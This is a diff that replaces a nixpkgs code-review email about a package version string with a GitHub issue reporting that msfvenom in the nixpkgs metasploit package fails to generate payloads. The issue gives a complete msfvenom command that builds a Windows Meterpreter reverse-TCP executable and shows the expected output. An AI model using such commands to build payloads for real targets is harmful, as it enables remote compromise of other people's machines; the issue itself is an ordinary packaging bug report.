@@ -1,22 +1,51 @@
-From: "happysalada" <happysalada@users.noreply.github.com>
+From: "ca5ua1" <ca5ua1@users.noreply.github.com>
 To: nixpkgs@nixlore.dev
-Subject: Re: [PATCH 0/2] python3Packages.scikit-posthocs: init at 0.7.0
-Date: Thu, 21 Sep 2023 00:14:18 +0000
-Message-ID: <256345.rc1332300609@nixpkgs.nixlore.dev>
-In-Reply-To: <256345.patch.035c3a97c62e@nixpkgs.nixlore.dev>
-References: <256345@nixpkgs.nixlore.dev> <256345.patch.035c3a97c62e@nixpkgs.nixlore.dev>
+Subject: Metasploit: msfvenom - Error: unloadable payload
+Date: Thu, 21 Sep 2023 00:15:52 +0000
+Message-ID: <256419@nixpkgs.nixlore.dev>
 List-Id: <nixpkgs.nixlore.dev>
-X-GitHub-URL: https://github.com/NixOS/nixpkgs/pull/256345#discussion_r1332300609
-X-GitHub-Login: happysalada
+X-GitHub-URL: https://github.com/NixOS/nixpkgs/issues/256419
+X-GitHub-Login: ca5ua1
 MIME-Version: 1.0
 Content-Type: text/plain; charset=UTF-8
 Content-Transfer-Encoding: 8bit
 
-> diff --git a/pkgs/tools/misc/seaborn-data/default.nix b/pkgs/tools/misc/seaborn-data/default.nix
-> @@ -0,0 +1,41 @@
-> +{ lib, newScope, fetchFromGitHub, unzip, stdenvNoCC }:
-> +let
-> +  base = {
-> +    version = "master";
+### Describe the bug
+Can't generate any payload in msfvenom.
 
-I missed something there. Version shouldn't be master, it should be "unstable-20xx-xx-xx" where the xx are replaced with the date of the commit you are choosing so 2023-09-16 for example.
+### Steps To Reproduce
+Steps to reproduce the behavior:
+1. `nix-shell -p metasploit`
+2. `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.15.62 -f exe -o payload.exe` or use any other payload
+
+### Expected behavior
+```
+┌──(root㉿kali)-[/home/casual/impacket/examples]
+└─# msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.15.62 -f exe -o payload.exe
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x64 from the payload
+No encoder specified, outputting raw payload
+Payload size: 510 bytes
+Final size of exe file: 7168 bytes
+Saved as: payload.exe
+
+```
+### Notify maintainers
+@makefu @fabaff
+
+### Metadata
+```console
+[user@system:~]$ nix-shell -p nix-info --run "nix-info -m"
+ - system: `"x86_64-linux"`
+ - host os: `Linux 6.5.2-zen1, NixOS, 23.11 (Tapir), 23.11.20230908.db9208a`
+ - multi-user?: `yes`
+ - sandbox: `yes`
+ - version: `nix-env (Nix) 2.17.0`
+ - channels(root): `"nixos-23.05, nixpkgs"`
+ - channels(casual): `""`
+ - nixpkgs: `/nix/var/nix/profiles/per-user/root/channels/nixos`
+
+```
+
+---
+GitHub: https://github.com/NixOS/nixpkgs/issues/256419
